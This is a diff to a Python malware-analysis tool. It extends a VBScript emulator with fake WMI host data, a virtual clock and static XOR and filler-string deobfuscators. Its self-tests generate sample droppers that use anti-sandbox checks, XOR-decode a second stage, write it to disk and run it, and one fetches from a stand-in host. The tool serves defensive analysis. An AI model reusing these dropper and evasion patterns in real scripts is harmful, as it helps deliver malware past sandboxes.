+        return [{"name": "11th Gen Intel(R) Core(TM) i7-1185G7 @ 3.00GHz", "numberofcores": 4,
+                 "numberoflogicalprocessors": 8, "manufacturer": "GenuineIntel", "maxclockspeed": 3000,
+                 "processorid": "BFEBFBFF000806C1", "deviceid": "CPU0", "architecture": 9}]
+    if c == "win32_bios":
+        return [{"manufacturer": "Dell Inc.", "serialnumber": "7KQ2M43", "smbiosbiosversion": "1.21.0",
+                 "version": "DELL   - 20170001", "name": "1.21.0", "releasedate": "20230612000000.000000+000"}]
+    if c in ("win32_diskdrive",):
+        return [{"model": "NVMe SAMSUNG MZVLB512HBJQ-000L7", "size": "512105932800", "caption":
+                 "NVMe SAMSUNG MZVLB512HBJQ-000L7", "interfacetype": "SCSI", "serialnumber": "0025_3881_91B0_1C2E",
+                 "deviceid": "\\\\.\\PHYSICALDRIVE0", "mediatype": "Fixed hard disk media"}]
+    if c in ("win32_logicaldisk", "win32_volume"):
+        return [{"deviceid": "C:", "name": "C:", "caption": "C:", "drivetype": 3, "filesystem": "NTFS",
+                 "size": "510770802688", "freespace": "201863467008", "volumeserialnumber": "5A3C1E2F",
+                 "volumename": "Windows"}]
+    if c == "win32_computersystemproduct":
+        return [{"name": "Latitude 7420", "vendor": "Dell Inc.", "identifyingnumber": "7KQ2M43",
+                 "uuid": "4C4C4544-0051-3210-8037-B7C04F4D3433", "version": ""}]
+    if c == "win32_videocontroller":
+        return [{"name": "Intel(R) Iris(R) Xe Graphics", "caption": "Intel(R) Iris(R) Xe Graphics",
+                 "adapterram": 1073741824, "videoprocessor": "Intel(R) Iris(R) Xe Graphics Family",
+                 "currenthorizontalresolution": 1920, "currentverticalresolution": 1080}]
+    if c == "win32_physicalmemory":
+        return [{"capacity": "8589934592", "manufacturer": "Micron", "speed": 3200} for _ in range(2)]
+    if c in ("win32_networkadapterconfiguration", "win32_networkadapter"):
+        return [{"description": "Intel(R) Wi-Fi 6 AX201 160MHz", "macaddress": "F4:26:79:3A:5C:12",
+                 "ipenabled": True, "ipaddress": _VbArray(items=["192.168.1.23", "fe80::1c2e:4b1a:9d3f:77a1"]),
+                 "defaultipgateway": _VbArray(items=["192.168.1.1"]), "dhcpenabled": True,
+                 "dnshostname": host, "name": "Intel(R) Wi-Fi 6 AX201 160MHz", "netenabled": True}]
+    if c == "antivirusproduct":
+        return [{"displayname": "Windows Defender", "productstate": 397568,
+                 "pathtosignedproductexe": "windowsdefender://"}]
+    if c in ("win32_useraccount",):
+        return [{"name": user, "fullname": "", "domain": host, "disabled": False, "localaccount": True,
+                 "sid": "S-1-5-21-3623811015-3361044348-30300820-1001"}]
+    if c == "win32_service":
+        return [{"name": n, "displayname": n, "state": "Running", "startmode": "Auto"}
+                for n in ("WinDefend", "wuauserv", "Spooler", "Dhcp", "Dnscache", "EventLog", "LanmanWorkstation")]
+    if c == "win32_startupcommand":
+        return [{"name": "OneDrive", "command": '"C:\\Program Files\\OneDrive\\OneDrive.exe" /background',
+                 "location": "HKU\\...\\Run", "user": user}]
+    return []
+
+
+_VB_WQL_FROM_RE = re.compile(r"(?is)\bfrom\s+(\w+)(?:\s+where\s+(.*))?$")
+_VB_WQL_COND_RE = re.compile(r"(?i)(\w+)\s*(=|<>|!=|like)\s*(?:'([^']*)'|\"([^\"]*)\"|(\S+))")
+
+
+def _vb_wql_match(row: dict, where: str) -> bool:
+    """Tiny WQL WHERE evaluator: ``a = 'x' [and|or b like '%y%']`` (unknown -> match)."""
+    results: list[bool] = []
+    joins = re.findall(r"(?i)\s(and|or)\s", " " + where + " ")
+    for m in _VB_WQL_COND_RE.finditer(where):
+        key, op, val = m.group(1).lower(), m.group(2).lower(), next(g for g in m.group(3, 4, 5) if g is not None)
+        if key not in row:
+            results.append(True)
+            continue
+        cur = _vb_str(row[key]).lower()
+        val = val.lower()
+        if op == "like":
+            rx = "^" + re.escape(val).replace("%", ".*").replace("_", ".") + "$"
+            ok = re.match(rx, cur) is not None
+        else:
+            ok = cur == val
+            ok = not ok if op in ("<>", "!=") else ok
+        results.append(ok)
+    if not results:
+        return True
+    out = results[0]
+    for j, r in zip(joins, results[1:]):
+        out = (out and r) if j.lower() == "and" else (out or r)
+    return out
+
+
+class _VbWmiObject(_VbObj):
+    """One WMI instance (SWbemObject): properties + a few methods."""
+
+    def __init__(self, emu: "_VbInterp", cls: str, row: dict[str, Any]) -> None:
+        super().__init__(emu)
+        self.progid = cls
+        self.props.update(row)
+
+    def m_terminate(self, *a: Any) -> int:
+        self.emu.log_obj(f"{self.progid}.Terminate {_vb_str(self.props.get('name'))}")
+        return 0
+
+    def m_getowner(self, *a: Any) -> int:
+        return 0
+
+    def m_create(self, cmd: Any = None, *a: Any) -> int:
+        self.emu.log_obj(f"{self.progid}.Create")
+        self.emu.add_run(_vb_str(cmd))
+        return 0
+
+    def m_properties_(self) -> _VbCollection:
+        return _VbCollection(self.emu, [_VbGeneric(self.emu, k) for k in self.props])
+
+
+class _VbWmiSet(_VbCollection):
+    progid = "SWbemObjectSet"
+
+    def m_itemindex(self, i: Any = None) -> Any:
+        i = _vb_int(i)
+        if i < 0 or i >= len(self.items):
+            raise _VbError("Subscript out of range")
+        return self.items[i]
+
+
+def _vb_wmi_query(emu: "_VbInterp", q: str) -> _VbWmiSet:
+    m = _VB_WQL_FROM_RE.search(q.strip())
+    cls = m.group(1) if m else q.strip()
+    rows = _vb_wmi_rows(cls, emu)
+    if m and m.group(2):
+        rows = [r for r in rows if _vb_wql_match(r, m.group(2))]
+    return _VbWmiSet(emu, [_VbWmiObject(emu, cls, r) for r in rows])
+
+
 class _VbWmi(_VbObj):
     progid = "SWbemServices"
 
@@ -14127,11 +15047,11 @@ class _VbWmi(_VbObj):
 
     def m_execquery(self, q: Any = None, *a: Any) -> _VbCollection:
         self.emu.log_obj(f"WMI.ExecQuery {_vb_str(q)}")
-        return _VbCollection(self.emu)
+        return _vb_wmi_query(self.emu, _vb_str(q))
 
     def m_instancesof(self, c: Any = None, *a: Any) -> _VbCollection:
         self.emu.log_obj(f"WMI.InstancesOf {_vb_str(c)}")
-        return _VbCollection(self.emu)
+        return _vb_wmi_query(self.emu, _vb_str(c))
 
 
 class _VbLocator(_VbObj):
@@ -14187,8 +15107,8 @@ class _VbWScript(_VbObj):
     def m_echo(self, *args: Any) -> None:
         self.emu.output.append(" ".join(_vb_str(a) for a in args))
 
-    def m_sleep(self, *a: Any) -> None:
-        return None
+    def m_sleep(self, ms: Any = None, *a: Any) -> None:
+        self.emu.sleep_ms(ms)
 
     def m_quit(self, *a: Any) -> None:
         raise _VbQuit()
@@ -14271,6 +15191,25 @@ class _VbApplication(_VbGeneric):
         return super().vb_call(name, args)
 
 
+class _VbFuncRef(_VbObj):
+    """``GetRef("name")``: a callable reference to a script Sub/Function."""
+
+    def __init__(self, emu: "_VbInterp", name: str) -> None:
+        super().__init__(emu)
+        self.pname = _vb_name(name.strip())
+        self.progid = f"GetRef({name.strip()[:100]})"
+
+    def vb_default(self, args: list) -> Any:
+        proc = self.emu.procs.get(self.pname)
+        if proc is None:
+            self.emu.log_obj(f"{self.progid}({', '.join(_vb_safe_repr(a) for a in args)})")
+            return None
+        return self.emu.call_proc_values(proc, list(args))
+
+    def vb_value(self) -> Any:
+        return self.vb_default([])
+
+
 class _VbProc:
     """A user Sub/Function."""
 
@@ -14286,9 +15225,9 @@ _VB_TOK_RE = re.compile(r"""
  (?P<ws>[ \t\f\v\u00a0\u3000]+)
 |(?P<nl>\r\n|\r|\n)
 |(?P<named>:=)
-|(?P<colon>:)
+|(?P<colon>:+(?!=))
 |(?P<comment>'[^\r\n]*)
-|(?P<str>"(?:[^"\r\n]|"")*")
+|(?P<str>"[^"\r\n]*(?:""[^"\r\n]*)*")
 |(?P<date>\#[0-9][0-9/\-:.\ APMapm]{0,30}\#)
 |(?P<hex>&[Hh][0-9A-Fa-f]+&?)
 |(?P<oct>&[Oo][0-7]+&?)
@@ -14324,11 +15263,14 @@ def _vb_tokenize(code: str) -> list[tuple[str, str, int]]:
         if kind in ("ws", "comment", "bad"):
             continue
         if kind == "nl":
-            toks.append(("nl", "\n", line))
+            if not toks or toks[-1][0] != "nl":
+                toks.append(("nl", "\n", line))
             line += 1
             continue
         if kind == "colon":
-            toks.append(("nl", ":", line))
+            # runs of ':' / blank lines (padding) collapse into one separator token
+            if not toks or toks[-1][0] != "nl":
+                toks.append(("nl", ":", line))
             continue
         if kind == "named":
             toks.append(("op", ":=", line))
@@ -15232,6 +16174,9 @@ class _VbInterp:
         self.exec_depth = 0
         self.rnd_state = 0x50000
         self.rnd_last = 0.0
+        #: virtual clock (seconds slept via WScript.Sleep etc.) so Timer/Now-based
+        #: sleep-skipping checks see the time pass that a real host would
+        self.vclock = 0.0
         self.g["wscript"] = _VbWScript(self)
         self.g["wsh"] = self.g["wscript"]
         self.g["err"] = _VbErr(self)
@@ -15257,6 +16202,16 @@ class _VbInterp:
         with contextlib.suppress(ValueError, TypeError):
             return _vb_datetime.date(*self.env_date)
         return _vb_datetime.date(*_VB_DEFAULT_DATE)
+
+    # -- virtual clock
+    def sleep_ms(self, ms: Any) -> None:
+        """Advance the virtual clock (never really sleeps)."""
+        with contextlib.suppress(Exception):
+            self.vclock += max(0.0, min(float(_vb_num(ms)), 86_400_000.0)) / 1000.0
+
+    def now_seconds(self) -> float:
+        """Seconds since midnight on the virtual clock (starts at noon; +1 ms per 1000 steps)."""
+        return (43200.0 + self.vclock + self.steps / 1_000_000.0) % 86400.0
 
     # -- capture helpers
     def log_obj(self, s: str) -> None:
@@ -15567,7 +16522,9 @@ class _VbInterp:
     def exec_call(self, target: tuple, argx: list) -> None:
         kind = target[0]
         if kind == "id":
-            self.call_name(target[1], argx)
+            v = self.call_name(target[1], argx)
+            if not argx and isinstance(v, _VbFuncRef):
+                v.vb_default([])
         elif kind in ("member", "wmember"):
             obj = self.with_obj() if kind == "wmember" else self.ev(target[1])
             self.member_call(obj, target[-1], self.ev_args(argx))
@@ -16180,6 +17137,55 @@ def _vbb_dstr(it: _VbInterp) -> str:
     return f"{d.month}/{d.day}/{d.year}"
 
 
+def _vbb_tstr(it: _VbInterp) -> str:
+    t = int(it.now_seconds())
+    h, m, sec = t // 3600, t // 60 % 60, t % 60
+    return f"{(h % 12) or 12}:{m:02d}:{sec:02d} {'PM' if h >= 12 else 'AM'}"
+
+
+_VB_TIME_RE = re.compile(r"(?i)(?:(\d{1,2})/(\d{1,2})/(\d{2,4}))?\s*(?:(\d{1,2}):(\d{2})(?::(\d{2}))?\s*([AP]M)?)?")
+
+
+def _vbb_parse_dt(v: Any) -> float | None:
+    """Seconds for a VB date/time string (``m/d/yyyy h:mm:ss AM``) or a number of days."""
+    if isinstance(v, (int, float)) and not isinstance(v, bool):
+        return float(v) * 86400.0
+    m = _VB_TIME_RE.fullmatch(_vb_str(v).strip())
+    if not m or not (m.group(1) or m.group(4)):
+        return None
+    days = 0.0
+    if m.group(1):
+        with contextlib.suppress(ValueError):
+            y = int(m.group(3))
+            days = float(_vb_datetime.date(y + 2000 if y < 100 else y, int(m.group(1)), int(m.group(2))).toordinal())
+    secs = 0.0
+    if m.group(4):
+        h = int(m.group(4)) % 12 if m.group(7) else int(m.group(4))
+        if (m.group(7) or "").upper() == "PM":
+            h += 12
+        secs = h * 3600 + int(m.group(5)) * 60 + int(m.group(6) or 0)
+    return days * 86400.0 + secs
+
+
+def _vbb_tpart(it: _VbInterp, a: list, which: int) -> int:
+    v = _vbb_arg(a, 0)
+    t = _vbb_parse_dt(v) if v is not None else None
+    t = int(it.now_seconds() if t is None else t % 86400)
+    return (t // 3600, t // 60 % 60, t % 60)[which]
+
+
+_VB_DATEDIFF_UNITS = {"s": 1, "n": 60, "h": 3600, "d": 86400, "y": 86400, "w": 604800, "ww": 604800}
+
+
+def _vbb_datediff(it: _VbInterp, a: list) -> int:
+    """DateDiff for second/minute/hour/day units on VB date strings (else 0)."""
+    unit = _vb_str(_vbb_arg(a, 0, "")).lower()
+    t1, t2 = _vbb_parse_dt(_vbb_arg(a, 1, "")), _vbb_parse_dt(_vbb_arg(a, 2, ""))
+    if t1 is None or t2 is None or unit not in _VB_DATEDIFF_UNITS:
+        return 0
+    return int((t2 - t1) // _VB_DATEDIFF_UNITS[unit])
+
+
 #: VB Weekday(): vbSunday = 1
 def _vbb_weekday(it: _VbInterp, a: list) -> int:
     return it.env_dt().isoweekday() % 7 + 1
@@ -16245,13 +17251,14 @@ _VB_BUILTINS: dict[str, Callable[[_VbInterp, list], Any]] = {
     "createobject": lambda it, a: it.create_object(_vb_str(_vbb_arg(a, 0, ""))),
     "getobject": lambda it, a: it.get_object(_vb_str(_vbb_arg(a, 0, "")) or _vb_str(_vbb_arg(a, 1, ""))),
     "environ": _vbb_environ,
-    "now": lambda it, a: _vbb_dstr(it) + " 12:00:00 PM", "date": lambda it, a: _vbb_dstr(it),
-    "time": lambda it, a: "12:00:00 PM",
-    "timer": lambda it, a: 43200.0, "year": lambda it, a: it.env_dt().year, "month": lambda it, a: it.env_dt().month,
-    "day": lambda it, a: it.env_dt().day, "hour": lambda it, a: 12, "minute": lambda it, a: 0,
-    "second": lambda it, a: 0,
+    "now": lambda it, a: _vbb_dstr(it) + " " + _vbb_tstr(it), "date": lambda it, a: _vbb_dstr(it),
+    "time": lambda it, a: _vbb_tstr(it),
+    "timer": lambda it, a: round(it.now_seconds(), 2), "year": lambda it, a: it.env_dt().year,
+    "month": lambda it, a: it.env_dt().month,
+    "day": lambda it, a: it.env_dt().day, "hour": lambda it, a: _vbb_tpart(it, a, 0),
+    "minute": lambda it, a: _vbb_tpart(it, a, 1), "second": lambda it, a: _vbb_tpart(it, a, 2),
     "weekday": _vbb_weekday, "dateadd": lambda it, a: _vb_str(_vbb_arg(a, 2, _VB_NOW)),
-    "datediff": lambda it, a: 0, "dateserial": lambda it, a: "1/1/2026", "timeserial": lambda it, a: "12:00:00 PM",
+    "datediff": _vbb_datediff, "dateserial": lambda it, a: "1/1/2026", "timeserial": lambda it, a: "12:00:00 PM",
     "datevalue": lambda it, a: _vb_str(_vbb_arg(a, 0, "")), "timevalue": lambda it, a: _vb_str(_vbb_arg(a, 0, "")),
     "formatdatetime": lambda it, a: _vb_str(_vbb_arg(a, 0, "")), "monthname": lambda it, a: "January",
     "weekdayname": lambda it, a: "Thursday",
@@ -16272,7 +17279,7 @@ _VB_BUILTINS: dict[str, Callable[[_VbInterp, list], Any]] = {
     "scriptengine": lambda it, a: "VBScript", "scriptenginemajorversion": lambda it, a: 5,
     "scriptengineminorversion": lambda it, a: 8, "scriptenginebuildversion": lambda it, a: 16384,
     "loadpicture": lambda it, a: _VbGeneric(it, "Picture"),
-    "getref": lambda it, a: _VbGeneric(it, f"GetRef({_vb_str(_vbb_arg(a, 0, ''))})"),
+    "getref": lambda it, a: _VbFuncRef(it, _vb_str(_vbb_arg(a, 0, ""))),
 }
 
 
@@ -16491,6 +17498,126 @@ def _vba_vipermonkey(code: str, timeout_s: float) -> dict | None:
     return res
 
 
+# --- static fallbacks (no interpreter) ---------------------------------------------
+# Used when emulation captured nothing: anti-analysis droppers sometimes defeat
+# the emulator, but their decoder is a fixed idiom that can be solved directly.
+
+_VBS_ARR_RE = re.compile(r"(?i)\b(\w+)\s*=\s*Array\(\s*(-?\d+(?:\s*,\s*-?\d+){3,})\s*\)")
+_VBS_SPLIT_RE = re.compile(r'(?i)\b(\w+)\s*=\s*Split\(\s*"(-?\d+(?:[;,|\s]+-?\d+){3,})"\s*,\s*"([^"]{1,3})"\s*\)')
+_VBS_KEYDIFF_RE = re.compile(r"(?i)\b(\w+)\(\s*(\w+)\s*\)\s*=\s*(?:C(?:Lng|Int|Byte)\(\s*)?(\w+)\(\s*\2\s*\)\s*\)?"
+                             r"\s*([-+]|Xor)\s*(?:C(?:Lng|Int|Byte)\(\s*)?(\w+)\(\s*\2\s*\)")
+_VBS_XOR_MOD = r"(\d+|\(?\s*UBound\(\s*\w+\s*\)\s*\+\s*1\s*\)?)"
+#: ``[Chr(][CLng(]data(i)[)] Xor key(i Mod n)`` (the Chr() may be applied on a later line)
+_VBS_XORCHR_RE = re.compile(r"(?i)(?:C(?:Lng|Int|Byte|Dbl)\(\s*)?\b(\w+)\(\s*(\w+)\s*\)\s*\)?\s*Xor\s+"
+                            r"(?:C(?:Lng|Int|Byte)\(\s*)?(\w+)\(\s*\(?\s*\2\s+Mod\s+" + _VBS_XOR_MOD + r"\s*\)?\s*\)")
+#: ``key(i Mod n) Xor data(i)``
+_VBS_XORCHR_REV_RE = re.compile(r"(?i)\b(\w+)\(\s*\(?\s*(\w+)\s+Mod\s+" + _VBS_XOR_MOD + r"\s*\)?\s*\)\s*Xor\s+"
+                                r"(?:C(?:Lng|Int|Byte|Dbl)\(\s*)?(\w+)\(\s*\2\s*\)")
+
+
+_VBS_XOR_HINT_RE = re.compile(r"(?i)\bXor\s+(?:C\w+\(\s*)?\w+\(\s*\(?\s*\w+\s+Mod\b|\bMod\s+[^()\r\n]{1,40}\)\s*\)?\s*Xor\b")
+
+
+def vbs_static_xor_decode(text: str) -> list[str]:
+    """Solve ``Chr(CLng(data(i)) Xor key(i Mod n))`` with ``key(i) = A(i) - B(i)`` statically.
+
+    ``data`` comes from ``Array(...)`` or ``Split("n;n;...", ";")``; the key is
+    a literal array or the element-wise difference/sum/xor of two arrays.
+    Returns the decoded strings that look like script/command text.
+    """
+    low = (text or "").lower()
+    if "xor" not in low or "chr" not in low or not _VBS_XOR_HINT_RE.search(text):
+        return []
+    arrays: dict[str, list[int]] = {}
+    for m in _VBS_ARR_RE.finditer(text):
+        arrays[m.group(1).lower()] = [int(x) for x in re.findall(r"-?\d+", m.group(2))][:_VB_MAX_ARRAY]
+    for m in _VBS_SPLIT_RE.finditer(text):
+        arrays[m.group(1).lower()] = [int(x) for x in re.findall(r"-?\d+", m.group(2))][:_VB_MAX_ARRAY]
+    ops = {"-": lambda x, y: x - y, "+": lambda x, y: x + y, "xor": lambda x, y: x ^ y}
+    for m in _VBS_KEYDIFF_RE.finditer(text):
+        dst, a, op, b = m.group(1).lower(), m.group(3).lower(), m.group(4).lower(), m.group(5).lower()
+        if a in arrays and b in arrays and dst not in arrays:
+            arrays[dst] = [ops[op](x, y) for x, y in zip(arrays[a], arrays[b])]
+    out: list[str] = []
+    uses = [(m.group(1), m.group(3), m.group(4)) for m in _VBS_XORCHR_RE.finditer(text)]
+    uses += [(m.group(4), m.group(1), m.group(3)) for m in _VBS_XORCHR_REV_RE.finditer(text)]
+    for dname, kname, mod in uses:
+        data, key = arrays.get(dname.lower()), arrays.get(kname.lower())
+        if not data or not key:
+            continue
+        n = int(mod) if mod.isdigit() else len(key)
+        n = min(n, len(key)) or len(key)
+        try:
+            dec = "".join(chr((v ^ key[i % n]) & 0xFFFF) for i, v in enumerate(data))
+        except (ValueError, OverflowError):
+            continue
+        if _vbs_text_valid(dec) and dec not in out:
+            out.append(dec)
+    return out
+
+
+#: ``Replace(<variable>, "<junk>" | <const var>, "")`` - a run-time filler remover
+_VBS_FILLER_REPL_RE = re.compile(r'(?i)\bReplace\(\s*[A-Za-z_]\w*\s*,\s*(?:"((?:[^"\r\n]|""){3,40})"|([A-Za-z_]\w*))'
+                                 r'\s*,\s*""\s*[,)]')
+_VBS_STR_LIT_RE = re.compile(r'"[^"\r\n]*(?:""[^"\r\n]*)*"')
+
+
+def vbs_strip_filler(text: str) -> tuple[str, list[str]]:
+    """Remove filler tokens that a wrapper ``f = Replace(s, "<junk>" | junkVar, "")`` strips at run time.
+
+    Only fillers that really occur inside several string literals are removed
+    (from literals only).  Returns ``(new_text, fillers)``; unchanged when none.
+    """
+    if not text or "replace" not in text.lower():
+        return text, []
+    fillers: list[str] = []
+    for rm in _VBS_FILLER_REPL_RE.finditer(text):
+        if rm.group(1) is not None:
+            f = rm.group(1).replace('""', '"')
+        else:
+            am = re.search(r'(?im)^[ \t:]*(?:Const[ \t]+)?' + re.escape(rm.group(2)) +
+                           r'[ \t]*=[ \t]*"((?:[^"\r\n]|""){3,40})"[ \t\r]*(?:$|[:\'])', text)
+            if am is None:
+                continue
+            f = am.group(1).replace('""', '"')
+        # a real filler sits inside several other literals
+        if f.strip() and f not in fillers and text.count(f) >= 4:
+            fillers.append(f)
+        if len(fillers) >= 8:
+            break
+    if not fillers:
+        return text, []
+    fillers.sort(key=len, reverse=True)
+
+    def _clean(m: re.Match) -> str:
+        lit = m.group(0)
+        if lit[1:-1].replace('""', '"') in fillers:
+            return lit  # the wrapper's own Replace() argument
+        for f in fillers:
+            lit = lit.replace(f.replace('"', '""'), "")
+        return lit
+    return _VBS_STR_LIT_RE.sub(_clean, text), fillers
+
+
+def _vbs_static_children(ctx: Any, layer: Any, text: str, name: str) -> list[Child] | None:
+    """Static fallbacks when the emulator captured nothing."""
+    kids: list[Child] = []
+    for i, dec in enumerate(vbs_static_xor_decode(text)[:8]):
+        kids.append(Child(dec.encode("utf-8"), technique="XOR char-code array decode (key = array difference), static",
+                          engine=name, kind="script", lang="vbscript", name=f"xor_decoded_{i + 1}.vbs",
+                          source=layer.label(), meta={"emulator": name, "capture": "static-xor"}))
+    if not kids:
+        cleaned, fillers = vbs_strip_filler(text)
+        if fillers and cleaned != text:
+            kids.append(Child(cleaned.encode("utf-8"), technique="String-literal filler token removal "
+                              f"({len(fillers)} filler(s) stripped by a Replace() wrapper)", engine=name,
+                              kind="script", lang="vbscript", name="filler_stripped.vbs", source=layer.label(),
+                              meta={"emulator": name, "capture": "static-filler", "fillers": fillers[:5]}))
+    if kids:
+        ctx.audit_event(name, "static-fallback", detail=f"children={len(kids)}")
+    return kids or None
+
+
 def _vbs_merge(a: dict, b: dict | None) -> dict:
     if not b:
         return a
@@ -16533,6 +17660,8 @@ def _vbs_run_engine(ctx: Any, layer: Any, vba: bool, name: str) -> list[Child] |
             layer.notes.append(f"Emulator output: {s[:300]}")
     key = res.get("env_key")
     kids = emu_children(ctx, layer, res, name, eval_lang="vbscript")
+    if not kids:
+        kids = _vbs_static_children(ctx, layer, text, name)
     if key:
         layer.meta["environment_keyed"] = key
         tags = layer.meta.setdefault("tags", [])
@@ -16790,6 +17919,122 @@ def _st_vbs_env_keyed() -> None:
         assert any(b"WScript.Echo" in k.data and k.meta.get("env_key") for k in kids), kids
     finally:
         ctx.cleanup()
+
+
+def _vbs_antisandbox_sample(payload: str, take_drop_path: bool = True) -> str:
+    """Benign anti-sandbox dropper: Timer/Sleep, env length, WMI process count, XOR(A - B) decode."""
+    a = [(i * 37 + 101) % 200 + 60 for i in range(16)]
+    b = [(i * 11 + 7) % 50 for i in range(16)]
+    key = [x - y for x, y in zip(a, b)]
+    data = ";".join(str(ord(ch) ^ key[i % 16]) for i, ch in enumerate(payload))
+    cond = "ok" if take_drop_path else "Not ok"
+    return ("Dim t0, sh, cn, un, ok, w, ps, n, p, k1, k2, k, d, o, i, v, s, fso, pth, f, ex\n"
+            "t0 = Timer\nWScript.Sleep 1500\nIf 33 = 40 Then WScript.Quit\n"
+            'Set sh = CreateObject("WScript.Shell")\n'
+            'cn = sh.ExpandEnvironmentStrings("%COMPUTERNAME%")\nun = sh.ExpandEnvironmentStrings("%USERNAME%")\n'
+            "ok = True\nIf Len(cn) < 3 Or Len(un) < 1 Then ok = False\n"
+            'On Error Resume Next\nSet w = GetObject("winmgmts:")\n'
+            'Set ps = w.ExecQuery("Select * From Win32_Process")\nn = 0\n'
+            "For Each p In ps\n  n = n + 1\nNext\nIf Err.Number <> 0 Then ok = False\n"
+            "If n > 0 And n < 8 Then ok = False\nIf ps.Count < 20 Then ok = False\nOn Error GoTo 0\n"
+            "If Timer - t0 < 1.4 Then ok = False\n"
+            f"k1 = Array({', '.join(map(str, a))})\nk2 = Array({', '.join(map(str, b))})\n"
+            "ReDim k(15)\nFor i = 0 To 15\n  k(i) = k1(i) - k2(i)\nNext\n"
+            f'd = Split("{data}", ";")\nReDim o(UBound(d))\n'
+            "For i = 0 To UBound(d)\n  v = CLng(d(i)) Xor k(i Mod 16)\n  o(i) = Chr(v)\nNext\n"
+            's = Join(o, "")\n'
+            f"If {cond} Then\n"
+            '  Set fso = CreateObject("Scripting.FileSystemObject")\n'
+            '  pth = fso.GetSpecialFolder(2) & "\\stage2.vbs"\n'
+            "  Set f = fso.CreateTextFile(pth, True)\n  f.Write s\n  f.Close\n"
+            '  sh.Run """wscript.exe"" //B //NoLogo """ & pth & """", 0, True\n  fso.DeleteFile pth\n'
+            'Else\n  ex = Join(Array("E", "x", "e", "c", "u", "t", "e"), "")\n  ExecuteGlobal s\nEnd If\n')
+
+
+_VBS_TEST_STAGE2 = ('Set h = CreateObject("MSXML2.XMLHTTP")\nh.Open "GET", "http://example.test/s2.txt", False\n'
+                    'WScript.Echo "hello"')
+
+
+@selftest("vbs emulator: anti-sandbox checks pass (Timer/Sleep, env, WMI process count) + XOR(A-B) drop", "emulators")
+def _st_vbs_antisandbox() -> None:
+    res = vbs_emulate("a = Timer\nWScript.Sleep 2000\nWScript.Echo Round(Timer - a)")
+    assert res["output"] == ["2"], res
+    res = vbs_emulate('Set w = GetObject("winmgmts:\\\\.\\root\\cimv2")\n'
+                      'WScript.Echo w.ExecQuery("Select * from Win32_Process").Count >= 30, '
+                      'w.ExecQuery("Select * from Win32_Process where Name = \'explorer.exe\'").Count, '
+                      'w.ExecQuery("Select * from Win32_Process where Name = \'vmtoolsd.exe\'").Count\n'
+                      'For Each c In w.ExecQuery("Select * from Win32_ComputerSystem")\n'
+                      'WScript.Echo c.Manufacturer, c.NumberOfLogicalProcessors\nNext')
+    assert res["output"] == ["True 1 0", "Dell Inc. 8"], res
+    code = _vbs_antisandbox_sample(_VBS_TEST_STAGE2)
+    res = vbs_emulate(code)
+    assert res["error"] is None, res["error"]
+    files = {f["path"]: base64.b64decode(f["data_b64"]) for f in res["files"]}
+    assert any(p.endswith("stage2.vbs") and d.decode() == _VBS_TEST_STAGE2 for p, d in files.items()), files
+    assert any("wscript.exe" in r and "stage2.vbs" in r for r in res["runs"]), res["runs"]
+    # the other branch: ExecuteGlobal of the constructed string
+    res = vbs_emulate(_vbs_antisandbox_sample(_VBS_TEST_STAGE2, take_drop_path=False))
+    assert _VBS_TEST_STAGE2 in res["evals"] and res["output"] == ["hello"], res
+    assert "http://example.test/s2.txt" in res["urls"]
+    # static fallback solves the same decoder without the interpreter
+    assert vbs_static_xor_decode(code) == [_VBS_TEST_STAGE2]
+    ctx = AnalysisContext(code.encode(), "as.vbs")
+    try:
+        layer = ctx.add_layer(code.encode())
+        layer.kind, layer.lang = "script", "vbscript"
+        kids = _vbs_engine(ctx, layer) or []
+        assert any(k.data == _VBS_TEST_STAGE2.encode() for k in kids), kids
+        kids = _vbs_static_children(ctx, layer, code, "vbs-emulator") or []
+        assert kids and kids[0].data == _VBS_TEST_STAGE2.encode()
+    finally:
+        ctx.cleanup()
+
+
+@selftest("vbs emulator: filler-token wrapper, GetRef, XMLDOM bin.base64 -> ADODB.Stream zip -> unzip -> run",
+          "emulators")
+def _st_vbs_filler_dropper() -> None:
+    filler = "/?<=.@,~^>"
+    inner = 'WScript.Echo "hello"'
+    buf = io.BytesIO()
+    with zipfile.ZipFile(buf, "w", zipfile.ZIP_DEFLATED) as zf:
+        zf.writestr("hello.vbs", inner)
+    b64 = base64.b64encode(buf.getvalue()).decode()
+    parts = [b64[i:i + 24] for i in range(0, len(b64), 24)]
+
+    def lit(s: str) -> str:
+        mid = len(s) // 2
+        return f'Cl("{s[:mid]}{filler}{s[mid:]}")'
+    code = ("::::::::::::::::::::::::::::::::\n' junk comment\n" * 50
+            + "Function Cl(s)\n  Cl = Replace(s, \"" + filler + "\", \"\")\nEnd Function\n"
+            + "Function Junk(a)\n  Junk = (a * 7 + 3) Mod 11\nEnd Function\n"
+            + "Sub Go(x, z)\n"
+            + f"  Set e = x.createElement({lit('b64')})\n  e.dataType = {lit('bin.base64')}\n"
+            + "  e.Text = " + " & ".join(lit(p) if len(p) > 1 else f'"{p}"' for p in parts) + "\n"
+            + f"  Set st = CreateObject({lit('ADODB.Stream')})\n"
+            + "  st.Type = 1\n  st.Open\n  st.Write e.nodeTypedValue\n"
+            + f"  st.SaveToFile {lit('C:\\Users\\Public\\p.zip')}, 2\n  st.Close\n"
+            + f"  Set sa = CreateObject({lit('Shell.Application')})\n"
+            + '  sa.Namespace("C:\\Users\\Public").CopyHere sa.Namespace("C:\\Users\\Public\\p.zip").Items, 4\n'
+            + '  sa.ShellExecute z & "hello.vbs", "", "", "open", 1\nEnd Sub\n'
+            + f"Set dom = CreateObject({lit('Microsoft.XMLDOM')})\nq = Junk(5)\n"
+            + 'Set g = GetRef("Go")\ng dom, "C:\\Users\\Public\\"\n')
+    cleaned, fillers = vbs_strip_filler(code)
+    assert fillers == [filler] and cleaned.count(filler) == 1 and '"Microsoft.XMLDOM"' in cleaned, fillers
+    t0 = time.monotonic()
+    res = vbs_emulate(code)
+    assert res["error"] is None and time.monotonic() - t0 < 10, res["error"]
+    files = {f["path"].lower(): base64.b64decode(f["data_b64"]) for f in res["files"]}
+    assert files.get("c:\\users\\public\\p.zip", b"").startswith(b"PK"), list(files)
+    assert files.get("c:\\users\\public\\hello.vbs") == inner.encode(), list(files)
+    assert "C:\\Users\\Public\\hello.vbs" in res["runs"], res["runs"]
+    res = vbs_emulate('Function F(s)\nF = Replace(s, "' + filler + '", "")\nEnd Function\n'
+                      'Set r = GetRef("F")\nWScript.Echo r("a' + filler + 'b")')
+    assert res["output"] == ["ab"], res
+    # ':' / comment padding is cheap to tokenize
+    t0 = time.monotonic()
+    pad = (":" * 2000 + "\n" + "' " + "x" * 200 + "\n") * 500
